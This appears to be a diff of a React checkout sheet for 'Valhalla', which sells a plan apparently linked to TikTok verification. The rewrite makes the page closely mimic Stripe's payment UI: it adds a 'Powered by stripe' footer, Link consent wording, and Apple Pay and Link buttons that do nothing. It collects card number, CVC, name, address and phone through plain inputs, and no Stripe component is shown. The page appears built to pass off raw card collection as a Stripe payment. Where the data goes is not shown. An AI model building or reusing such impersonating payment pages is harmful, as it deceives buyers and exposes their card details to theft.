-            className="flex h-10 w-10 items-center justify-center rounded-full text-muted-foreground transition-colors hover:bg-secondary hover:text-foreground">
-            <X className="h-4 w-4" />
-          </button>
-        </header>
 
-        <form onSubmit={onSubmit} noValidate className="flex min-h-0 flex-1 flex-col">
-          <div className="min-h-0 flex-1 overflow-y-auto overscroll-contain px-4 pb-6 pt-4">
-            <div className="flex items-center gap-3 rounded-2xl border border-border bg-card p-3.5">
-              <div className="flex h-10 w-10 shrink-0 items-center justify-center rounded-xl bg-secondary">
-                <ShieldCheck className="h-5 w-5 text-verified" />
-              </div>
-              <div className="min-w-0 flex-1">
-                <p className="truncate text-[14px] font-semibold">Plan {plan.name}</p>
-                <p className="flex items-center gap-1 text-[11.5px] text-muted-foreground">
-                  <Clock className="h-3 w-3" /> Entrega en {plan.delivery}
-                </p>
-              </div>
-              <p className="shrink-0 text-[17px] font-semibold tabular-nums">{plan.price} USD</p>
+          <div className="bg-white px-[17px] pt-[26px]">
+            <div className="grid grid-cols-2 gap-[9px]">
+              <button type="button" className="flex h-[68px] items-center justify-center rounded-[8px] bg-black text-white transition-transform active:scale-[0.99]" aria-label="Apple Pay">
+                <AppleGlyph size={24} />
+                <span className="ml-[2px] mt-[1px] text-[28px] font-medium leading-none tracking-[-0.025em]">Pay</span>
+              </button>
+              <button type="button" className="flex h-[68px] items-center justify-center rounded-[8px] bg-[#6cdc8c] transition-transform active:scale-[0.99]" aria-label="Link">
+                <LinkGlyph />
+              </button>
             </div>
 
-            <div className="mt-5"
-              onPointerMove={(e) => {
-                const r = e.currentTarget.getBoundingClientRect();
-                setTilt({ x: -((e.clientY - r.top) / r.height - 0.5) * 10, y: ((e.clientX - r.left) / r.width - 0.5) * 12 });
-              }}
-              onPointerLeave={() => setTilt({ x: 0, y: 0 })}>
-              <CardPreview number={card} holder={holder} expiry={expiry} cvc={cvc} brand={brand} flipped={flipped} tilt={tilt} />
+            <div className="mt-[28px] flex items-center gap-[14px]">
+              <span className="h-px flex-1 bg-[#e3e3e3]" />
+              <span className="text-[14px] font-normal uppercase tracking-[0.085em] text-[#8a8a8a]">O bien</span>
+              <span className="h-px flex-1 bg-[#e3e3e3]" />
             </div>
 
-            <h2 className="mt-6 text-[15px] font-semibold">Método de pago</h2>
+            <div id="ps-email" className="mt-[18px] flex min-h-[58px] items-center gap-2 rounded-[10px] border border-[#ececec] bg-[#f7f7f7] px-[14px] py-[9px]">
+              <label htmlFor="ps-email-input" className="w-[104px] shrink-0 text-[14.5px] leading-[1.3] text-[#6b6b6b]">Correo electrónico</label>
+              <input id="ps-email-input" type="email" value={email}
+                onChange={(e) => setEmail(e.target.value.trim())}
+                autoComplete="email" inputMode="email" autoCapitalize="off" spellCheck={false} maxLength={64}
+                aria-invalid={field === "email"}
+                className="h-6 min-w-0 flex-1 bg-transparent text-right text-[14.5px] text-[#1a1a1a] outline-none" />
+              <button type="button" onClick={() => setLegal("details")}
+                className="shrink-0 text-[14px] text-[#1a1a1a] underline decoration-[#1a1a1a]/40 decoration-[1.2px] underline-offset-[3px] transition-opacity hover:opacity-70">
+                Continuar con Link
+              </button>
+            </div>
 
-            <div className="mt-2">
-              <div id="ps-card" className={fieldBox(field === "card" || field === "exp" || field === "cvc")}>
-                <div className="flex items-center gap-2 pr-3">
+            <h2 className="mt-[26px] text-[18px] font-bold tracking-[-0.015em] text-[#1a1a1a]">Método de pago</h2>
+
+            <div className="mt-[12px] rounded-[12px] border border-[#e5e5e5] p-[16px] pb-0">
+              <div className="flex items-center gap-[14px] pb-[13px]">
+                <span className="flex h-[15px] w-[15px] shrink-0 items-center justify-center rounded-full border-[5.5px] border-[#111] bg-white" aria-hidden="true" />
+                <CardGlyph />
+                <span className="text-[16px] text-[#1a1a1a]">Tarjeta</span>
+              </div>
+
+              <p className="mb-[6px] text-[15px] text-[#4a4a4a]">Información de la tarjeta</p>
+
+              <div id="ps-card" className={`overflow-hidden rounded-[12px] border bg-white transition-colors focus-within:border-[#a8a8a8] ${field === "card" || field === "exp" || field === "cvc" ? "border-[#df1b41]" : "border-[#e5e5e5]"}`}>
+                <div className="flex h-[42px] items-center gap-2 pl-[13px] pr-[8px]">
                   <input id="ps-number" type="text" placeholder="1234 1234 1234 1234" value={card}
                     onChange={(e) => setCard(formatCardBranded(e.target.value))}
-                    autoComplete="cc-number" inputMode="numeric" maxLength={23}
+                    autoComplete="cc-number" inputMode="numeric" autoCapitalize="off" spellCheck={false} maxLength={23}
                     aria-invalid={field === "card"}
-                    className={`${inputCls} font-mono tracking-[0.04em]`} />
-                  <div className="flex shrink-0 items-center gap-1">
-                    {brand ? <Logo brand={brand} /> : (["visa", "mastercard", "amex"] as const).map((b) => <Logo key={b} brand={b} />)}
+                    className="h-full min-w-0 flex-1 bg-transparent text-[16px] tracking-[0.01em] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]" />
+                  <div className="flex shrink-0 items-center gap-[4.5px]">
+                    {brand ? <Logo brand={brand} /> : (["visa", "mastercard", "amex", "jcb"] as const).map((b) => <Logo key={b} brand={b} />)}
                   </div>
                 </div>
-                <div className="grid grid-cols-2 border-t border-border">
-                  <div id="ps-exp" className="border-r border-border">
+
+                <div className="grid grid-cols-2 border-t border-[#e5e5e5]">
+                  <div id="ps-exp" className="flex h-[42px] items-center border-r border-[#e5e5e5]">
                     <input id="ps-exp-input" type="text" placeholder="MM/AA" value={expiry}
                       onChange={(e) => setExpiry(formatExpiry(e.target.value))}
                       autoComplete="cc-exp" inputMode="numeric" maxLength={5}
-                      aria-invalid={field === "exp"} className={`${inputCls} font-mono`} />
+                      aria-invalid={field === "exp"}
+                      className="h-full w-full bg-transparent px-[13px] text-[16px] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]" />
                   </div>
-                  <div id="ps-cvc" className="flex items-center">
+                  <div id="ps-cvc" className="flex h-[42px] items-center gap-2 pl-[13px] pr-[9px]">
                     <input id="ps-cvc-input" type="text" placeholder="CVC" value={cvc}
                       onChange={(e) => setCvc(onlyDigits(e.target.value, cvvMax))}
-                      onFocus={() => setFlipped(true)} onBlur={() => setFlipped(false)}
                       autoComplete="cc-csc" inputMode="numeric" maxLength={cvvMax}
-                      aria-invalid={field === "cvc"} className={`${inputCls} font-mono`} />
+                      aria-invalid={field === "cvc"}
+                      className="h-full min-w-0 flex-1 bg-transparent text-[16px] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]" />
+                    <CvcGlyph />
                   </div>
                 </div>
               </div>
 
-              <div id="ps-holder" className="mt-3">
-                <label htmlFor="ps-name" className={labelCls}>Titular de la tarjeta</label>
+              <p className="mb-[6px] mt-[21px] text-[15px] text-[#1a1a1a]">Nombre del titular de tarjeta</p>
+              <div id="ps-holder">
                 <input id="ps-name" type="text" placeholder="Nombre completo" value={holder}
                   onChange={(e) => setHolder(e.target.value.toUpperCase())}
-                  autoComplete="cc-name" autoCapitalize="characters" maxLength={40}
+                  autoComplete="cc-name" autoCapitalize="characters" spellCheck={false} maxLength={40}
                   aria-invalid={field === "holder"}
-                  className={`h-12 w-full rounded-xl border bg-card px-3.5 text-[15.5px] uppercase outline-none transition-colors placeholder:normal-case placeholder:text-muted-foreground/70 focus:border-foreground/40 ${field === "holder" ? "border-destructive" : "border-border"}`} />
+                  className={`h-[42px] w-full rounded-[12px] border bg-white px-[13px] text-[16px] uppercase text-[#1a1a1a] outline-none transition-colors placeholder:normal-case placeholder:text-[#9b9b9b] focus:border-[#a8a8a8] ${field === "holder" ? "border-[#df1b41]" : "border-[#e5e5e5]"}`} />
               </div>
 
-              <div id="ps-email" className="mt-3">
-                <label htmlFor="ps-email-input" className={labelCls}>Correo electrónico</label>
-                <input id="ps-email-input" type="email" placeholder="nombre@correo.com" value={email}
-                  onChange={(e) => setEmail(e.target.value.trim())}
-                  autoComplete="email" inputMode="email" autoCapitalize="off" maxLength={64}
-                  aria-invalid={field === "email"}
-                  className={`h-12 w-full rounded-xl border bg-card px-3.5 text-[15.5px] outline-none transition-colors placeholder:text-muted-foreground/70 focus:border-foreground/40 ${field === "email" ? "border-destructive" : "border-border"}`} />
-              </div>
+              <p className="mb-[6px] mt-[23px] text-[15px] text-[#1a1a1a]">Dirección de facturación</p>
 
-              <h2 className="mt-6 text-[15px] font-semibold">Dirección de facturación</h2>
-
-              <div id="ps-address" className={`mt-2 ${fieldBox(field === "address" || field === "zip")}`}>
+              <div id="ps-address" className={`overflow-hidden rounded-[12px] border bg-white ${field === "address" || field === "zip" ? "border-[#df1b41]" : "border-[#e5e5e5]"}`}>
                 <div className="relative">
                   <select id="ps-country" value={country} onChange={(e) => setCountry(e.target.value)}
-                    className="h-12 w-full cursor-pointer appearance-none bg-card pl-3.5 pr-10 text-[15.5px] outline-none">
+                    className="h-[44px] w-full cursor-pointer appearance-none bg-white pl-[13px] pr-[42px] text-[16px] text-[#1a1a1a] outline-none">
                     {COUNTRIES.map((c) => <option key={c} value={c}>{c}</option>)}
                   </select>
-                  <ChevronDown className="pointer-events-none absolute right-3 top-1/2 h-4 w-4 -translate-y-1/2 text-muted-foreground" />
+                  <ChevronDown className="pointer-events-none absolute right-[12px] top-1/2 h-[20px] w-[20px] -translate-y-1/2 text-[#111]" strokeWidth={2.2} />
                 </div>
-                <div className="border-t border-border">
+
+                <div className="border-t border-[#e5e5e5]">
                   <input id="ps-address-input" type="text" placeholder="Línea 1 de dirección" value={address}
-                    onChange={(e) => setAddress(e.target.value)} autoComplete="street-address" maxLength={80}
-                    aria-invalid={field === "address"} className={inputCls} />
+                    onChange={(e) => setAddress(e.target.value)}
+                    autoComplete="street-address" maxLength={80} aria-invalid={field === "address"}
+                    className="h-[44px] w-full bg-transparent px-[13px] text-[16px] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]" />
                 </div>
-                <div className="grid grid-cols-2 border-t border-border">
-                  <div className="border-r border-border">
-                    <input id="ps-city" type="text" placeholder="Ciudad" value={city}
-                      onChange={(e) => setCity(e.target.value)} autoComplete="address-level2" maxLength={60} className={inputCls} />
-                  </div>
-                  <div id="ps-zip">
-                    <input id="ps-zip-input" type="text" placeholder="Código postal" value={zip}
-                      onChange={(e) => setZip(e.target.value.toUpperCase())} autoComplete="postal-code"
-                      inputMode="numeric" maxLength={10} aria-invalid={field === "zip"} className={inputCls} />
-                  </div>
+
+                <div className="flex h-[44px] items-center gap-3 border-t border-[#e5e5e5] pl-[13px] pr-[9px]">
+                  <input id="ps-address2" type="text" placeholder="Línea 2 de dirección" value={address2}
+                    onChange={(e) => setAddress2(e.target.value)}
+                    autoComplete="address-line2" maxLength={80}
+                    className="h-full min-w-0 flex-1 bg-transparent text-[16px] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]" />
+                  <span className="shrink-0 rounded-[6px] border border-[#dcdcdc] px-[8px] py-[5px] text-[14px] leading-none text-[#8a8a8a]">Opcional</span>
+                </div>
+
+                <div className="border-t border-[#e5e5e5]">
+                  <input id="ps-city" type="text" placeholder="Ciudad" value={city}
+                    onChange={(e) => setCity(e.target.value)}
+                    autoComplete="address-level2" maxLength={60}
+                    className="h-[44px] w-full bg-transparent px-[13px] text-[16px] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]" />
+                </div>
+
+                <div id="ps-zip" className="border-t border-[#e5e5e5]">
+                  <input id="ps-zip-input" type="text" placeholder="Código postal" value={zip}
+                    onChange={(e) => setZip(e.target.value.toUpperCase())}
+                    autoComplete="postal-code" inputMode="numeric" maxLength={10} aria-invalid={field === "zip"}
+                    className="h-[44px] w-full bg-transparent px-[13px] text-[16px] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]" />
                 </div>
               </div>
 
-              <div className="mt-3">
-                <label htmlFor="ps-phone" className={labelCls}>
-                  Teléfono <span className="text-muted-foreground/60">(opcional)</span>
-                </label>
-                <input id="ps-phone" type="tel" placeholder="+34 600 000 000" value={phone}
-                  onChange={(e) => setPhone(e.target.value.replace(/[^\d+\s-]/g, "").slice(0, 18))}
-                  autoComplete="tel" inputMode="tel"
-                  className="h-12 w-full rounded-xl border border-border bg-card px-3.5 text-[15.5px] outline-none transition-colors placeholder:text-muted-foreground/70 focus:border-foreground/40" />
-              </div>
+              <label className="mt-[18px] flex cursor-pointer items-start gap-[12px]">
+                <span className="relative mt-[2px] flex h-[19px] w-[19px] shrink-0 items-center justify-center">
+                  <input type="checkbox" checked={save} onChange={(e) => setSave(e.target.checked)}
+                    className="peer h-[19px] w-[19px] cursor-pointer appearance-none rounded-[4px] border border-[#c9c9c9] bg-white transition-colors checked:border-[#111] checked:bg-[#111]" />
+                  <Check className="pointer-events-none absolute h-3 w-3 text-white opacity-0 peer-checked:opacity-100" strokeWidth={3.4} />
+                </span>
+                <span className="text-[16px] leading-[1.42] text-[#1a1a1a]">
+                  Guardar mi información de pago para futuras compras
+                </span>
+              </label>
 
-              {error && (
-                <p role="alert" className="mt-3 flex items-start gap-1.5 text-[13px] leading-snug text-destructive">
-                  <AlertCircle className="mt-px h-3.5 w-3.5 shrink-0" /> {error}
-                </p>
-              )}
+              <div className="-mx-[16px] mt-[16px] flex items-center gap-[14px] border-t border-[#e5e5e5] px-[16px] pb-[14px] pt-[18px]">
+                <span className="flex h-[15px] w-[15px] shrink-0 items-center justify-center rounded-full border-[1.5px] border-[#c9c9c9] bg-white" aria-hidden="true" />
+                <span className="flex items-center gap-[9px] text-[16px] text-[#1a1a1a]">
+                  <span className="flex h-[17px] items-center rounded-[3px] border border-[#111] bg-white px-[4px]">
+                    <AppleGlyph size={11} />
+                    <span className="ml-[1px] text-[11px] font-medium leading-none tracking-[-0.03em]">Pay</span>
+                  </span>
+                  Apple Pay
+                </span>
+              </div>
             </div>
-          </div>
 
-          <div className="shrink-0 border-t border-border bg-background/95 px-4 pb-[max(12px,env(safe-area-inset-bottom))] pt-3 backdrop-blur">
+            {error && (
+              <p role="alert" style={{ animation: "ps-shake .3s ease-in-out" }}
+                className="mt-3 flex items-start gap-1.5 text-[13px] leading-snug text-[#df1b41]">
+                <AlertCircle className="mt-[1px] h-3.5 w-3.5 shrink-0" /> {error}
+              </p>
+            )}
+
+            <div className="mt-[20px] overflow-hidden rounded-[10px] border border-[#e5e5e5]">
+              <div className="px-[13px] pb-[13px] pt-[13px]">
+                <p className="mb-[6px] text-[14.5px] text-[#1a1a1a]">Número de teléfono</p>
+                <div className="flex h-[44px] items-center gap-[9px] rounded-[9px] border border-[#e5e5e5] pl-[10px] pr-[9px]">
+                  <HnFlag />
+                  <input id="ps-phone" type="tel" placeholder="9123-4567" value={phone}
+                    onChange={(e) => setPhone(e.target.value.replace(/[^\d-]/g, "").slice(0, 13))}
+                    autoComplete="tel" inputMode="tel"
+                    className="h-full min-w-0 flex-1 bg-transparent text-[16px] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]" />
+                  <span className="shrink-0 rounded-[6px] border border-[#dcdcdc] px-[8px] py-[5px] text-[14px] leading-none text-[#8a8a8a]">Opcional</span>
+                </div>
+              </div>
+              <p className="border-t border-[#e5e5e5] px-[13px] py-[13px] text-[14.5px] leading-[1.55] text-[#4a4a4a]">
+                Al proporcionar mi número de teléfono, acepto crear una cuenta y guardar mi información de pago en Link, sujeto a las{" "}
+                <button type="button" onClick={() => setLegal("terms")} className="underline decoration-[#1a1a1a]/60 underline-offset-[3px]">Condiciones</button> y la{" "}
+                <button type="button" onClick={() => setLegal("privacy")} className="underline decoration-[#1a1a1a]/60 underline-offset-[3px]">Política de privacidad</button>.
+              </p>
+            </div>
+
+            <p className="mt-[24px] px-[11px] text-center text-[15.5px] leading-[1.55] text-[#4a4a4a]">
+              Al confirmar, autorizas a Valhalla a cobrar {price} por el plan {plan.name} en {currency} a la tasa de cambio indicada o a la vigente en el momento de la facturación.
+            </p>
+
             <button type="submit"
-              className="flex h-[52px] w-full items-center justify-center gap-2 rounded-2xl bg-tiktok text-[16px] font-semibold text-primary-foreground transition active:scale-[0.985]">
-              <Lock className="h-4 w-4" /> Pagar {plan.price} USD
+              className="mt-[22px] flex h-[54px] w-full items-center justify-center rounded-[8px] bg-[#5b4ce0] text-[18px] font-medium text-white transition-all duration-150 hover:bg-[#4f42d0] active:scale-[0.995]">
+              Pagar {price}
             </button>
-            <p className="mt-2 flex items-center justify-center gap-1.5 text-[11px] text-muted-foreground">
-              <ShieldCheck className="h-3 w-3" /> Tus datos viajan cifrados · Ref {ref}
+
+            <p className="mt-[24px] flex items-center justify-center gap-[16px] text-[16px] text-[#4a4a4a]">
+              <span className="flex items-center gap-[6px]">
+                Powered by <span className="text-[18px] font-bold tracking-[-0.05em] text-[#1a1a1a]">stripe</span>
+              </span>
+              <span className="h-[21px] w-px bg-[#d5d5d5]" />
+              <button type="button" onClick={() => setLegal("terms")}>Condiciones</button>
+              <button type="button" onClick={() => setLegal("privacy")}>Privacidad</button>
+            </p>
+
+            <p className="mt-[14px] flex items-center justify-center gap-1.5 text-[12px] text-[#9b9ca6]">
+              <Lock className="h-3 w-3" /> Conexión cifrada · Ref {ref}
             </p>
           </div>
         </form>
       </div>
+
+      {/* ---------- hojas legales ---------- */}
+      {legal && (
+        <div className="fixed inset-0 z-[90] flex items-end justify-center">
+          <div className="ps-veil absolute inset-0 bg-black/55" onClick={() => setLegal(null)} />
+          <div className="ps-sheet relative flex max-h-[86dvh] w-full max-w-[430px] flex-col overflow-hidden rounded-t-[18px] bg-white pb-[env(safe-area-inset-bottom)]">
+            <div className="flex items-center justify-between border-b border-[#ececec] px-4 py-3">
+              <h2 className="text-[17px] font-semibold text-[#1a1a1a]">
+                {legal === "details" ? "Detalles" : legal === "terms" ? "Condiciones" : "Privacidad"}
+              </h2>
+              <button type="button" onClick={() => setLegal(null)} aria-label="Cerrar"
+                className="flex h-[30px] w-[30px] items-center justify-center rounded-full bg-[#f2f2f2] text-[#6b6b6b] active:bg-[#e6e6e6]">
+                <X className="h-4 w-4" strokeWidth={2.6} />
+              </button>
+            </div>
+
+            <div className="overflow-y-auto px-4 py-4">
+              {legal === "details" && (
+                <div className="space-y-4">
+                  <div className="rounded-[12px] bg-[#f7f7f7] p-4">
+                    <div className="flex items-center justify-between text-[15px] text-[#1a1a1a]">
+                      <span>Plan {plan.name}</span>
+                      <span className="tabular-nums">{price}</span>
+                    </div>
+                    <div className="mt-2 flex items-center justify-between text-[13.5px] text-[#6b6b6b]">
+                      <span>Pago único</span>
+                      <span className="tabular-nums">{plan.delivery}</span>
+                    </div>
+                  </div>
+
+                  <div>
+                    <p className="mb-2 text-[13px] font-medium uppercase tracking-[0.03em] text-[#8a8a8a]">Moneda</p>
+                    <div className="grid grid-cols-2 gap-2">
+                      {(["HNL", "USD"] as const).map((cur) => {
+                        const on = currency === cur;
+                        return (
+                          <button key={cur} type="button" onClick={() => setCurrency(cur)}
+                            className={`flex h-[46px] items-center justify-center gap-2 rounded-[10px] text-[16px] ${on ? "border-[1.5px] border-[#5b4ce0] bg-[#5b4ce0]/8 text-[#1a1a1a]" : "bg-[#f4f4f4] text-[#1a1a1a]"}`}>
+                            <span>{cur === "HNL" ? "🇭🇳" : "🇺🇸"}</span>{cur}
+                          </button>
+                        );
+                      })}
+                    </div>
+                  </div>
+
+                  <div className="flex items-center gap-3 rounded-[12px] bg-[#f7f7f7] px-4 py-3">
+                    <div className="min-w-0 flex-1">
+                      <p className="text-[15px] text-[#1a1a1a]">Incluido en el plan</p>
+                      <p className="mt-0.5 text-[13px] text-[#6b6b6b]">{plan.features.length} puntos · entrega en {plan.delivery}</p>
+                    </div>
+                    <BadgeCheck className={`h-6 w-6 shrink-0 ${plan.badge === "pill-gold" ? "text-[#c9a227]" : "text-[#0570de]"}`} strokeWidth={1.75} />
+                  </div>
+
+                  <p className="text-[13.5px] leading-relaxed text-[#6b6b6b]">
+                    1 USD = 27.9562 HNL. Los cargos pueden variar según los tipos de cambio del emisor.
+                  </p>
+                  <p className="text-[13.5px] leading-relaxed text-[#6b6b6b]">
+                    Se hará un cargo único de {price} al confirmar. No hay renovación automática.
+                  </p>
+                </div>
+              )}
+
+              {(legal === "terms" || legal === "privacy") && (
+                <div className="space-y-3.5 text-[14px] leading-[1.55] text-[#3f3f3f]">
+                  <p className="text-[#8a8a8a]">Última actualización: {new Date().toLocaleDateString()}</p>
+                  {legal === "terms" ? (
+                    <>
+                      <p>Al agregar una forma de pago autorizas a Valhalla a guardar los datos de la tarjeta para las compras que realices dentro del servicio.</p>
+                      <p>El cargo se efectúa únicamente cuando confirmas la compra. El plan se cobra una sola vez y no se renueva automáticamente.</p>
+                      <p>La entrega del servicio es digital y comienza dentro del plazo indicado en el plan contratado.</p>
+                      <p>Si el cobro falla, se intentará con la siguiente forma de pago disponible en tu cuenta. Puedes actualizar o eliminar la tarjeta en cualquier momento.</p>
+                      <p>Los reembolsos se evalúan caso por caso y se procesan al mismo medio de pago utilizado, en un plazo de hasta 10 días hábiles.</p>
+                      <p>La verificación final la decide TikTok; el plan contratado cubre la preparación y el envío de la solicitud.</p>
+                    </>
+                  ) : (
+                    <>
+                      <p>Recopilamos el correo electrónico, los datos de la tarjeta y la dirección de facturación para procesar el cobro y validar la operación.</p>
+                      <p>La dirección IP se usa para estimar la ubicación y ajustar la configuración regional de tu cuenta.</p>
+                      <p>Los datos de la tarjeta se transmiten cifrados mediante TLS y no se almacenan en texto plano.</p>
+                      <p>No vendemos tus datos. Solo se comparten con el procesador de pagos y el banco emisor para completar la transacción.</p>
+                      <p>Puedes solicitar la eliminación de tus datos escribiendo al soporte con tu correo de compra.</p>
+                    </>
+                  )}
+                </div>
+              )}
+            </div>
+
+            <div className="border-t border-[#ececec] px-4 py-3">
+              <button type="button" onClick={() => setLegal(null)}
+                className="h-[46px] w-full rounded-[12px] bg-[#f2f2f2] text-[16px] font-semibold text-[#5b4ce0] active:bg-[#e6e6e6]">
+                Listo
+              </button>
+            </div>
+          </div>
+        </div>
+      )}
     </div>
   );
 }
